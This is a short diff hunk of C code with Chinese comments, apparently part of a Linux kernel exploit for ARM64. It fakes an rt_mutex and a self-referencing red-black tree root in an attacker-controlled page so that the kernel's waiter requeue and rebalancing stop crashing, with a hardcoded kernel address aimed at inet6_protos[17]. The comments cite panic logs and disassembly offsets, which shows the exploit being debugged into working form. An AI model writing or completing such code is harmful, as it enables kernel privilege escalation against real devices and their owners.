@@ -2748,7 +2748,19 @@ static void stamp_waiter(void)
             uint64_t _proto = _bufa + 0xC8UL;
             uint64_t _tgt = 0xffffff800ac2df48ULL + 17ULL * 8ULL;   /* &inet6_protos[17] */
             *(uint64_t *)(buf + 0x28) = 0;      /* wait_lock（低32位=0 ⇒ trylock 成功） */
-            *(uint64_t *)(buf + 0x38) = 0;      /* lk+0x10 rb_node = 0 */
+            /* ★A608: requeue 的 rb_link_node 会把 parent 当非空用（KP2040 fault=0x8 = [0+8]）。
+             * 给 waiters.rb_node 放一个页内合法假节点（buf+0x50，位于锁与 waiter 之间的空白区）：
+             *   pc=0（黑根）、right=0、left=0 ⇒ 插入时 parent 非空、link 指向我们自己的页。 */
+            *(uint64_t *)(buf + 0x38) = getenv("G12_TREE_ROOT")
+                ? (_bufa + 0x50UL) : 0;         /* lk+0x10 waiters.rb_node */
+            if (getenv("G12_TREE_ROOT")) {
+                /* ★A608b: 红黑再平衡在 rb_insert_color_cached+0x44 会做 ldr x10,[parent_pc,#8]；
+                 * 若 parent_pc 为 0 就 fault 0x8（KP2040/2045）。让假根**自指**（黑、parent=自己）
+                 * ⇒ [self+8] 落在我们自己的盖章页内，永远可读。 */
+                *(uint64_t *)(buf + 0x50) = (_bufa + 0x50UL);
+                *(uint64_t *)(buf + 0x58) = 0;  /* fake_root.rb_right */
+                *(uint64_t *)(buf + 0x60) = 0;  /* fake_root.rb_left  */
+            }
             /* ★A592: leftmost 设成 waiter 自身 —— 反汇编 +0x7e4 的退出路径要求
              * leftmost->lock == lock（waiter+0x38 已是 lk ✓）且 leftmost->task 可唤醒
              * （waiter+0x30 = g_task ✓）⇒ 走 +0x820 wake_up_process → +0x828 unlock_irq → 干净返回。 */
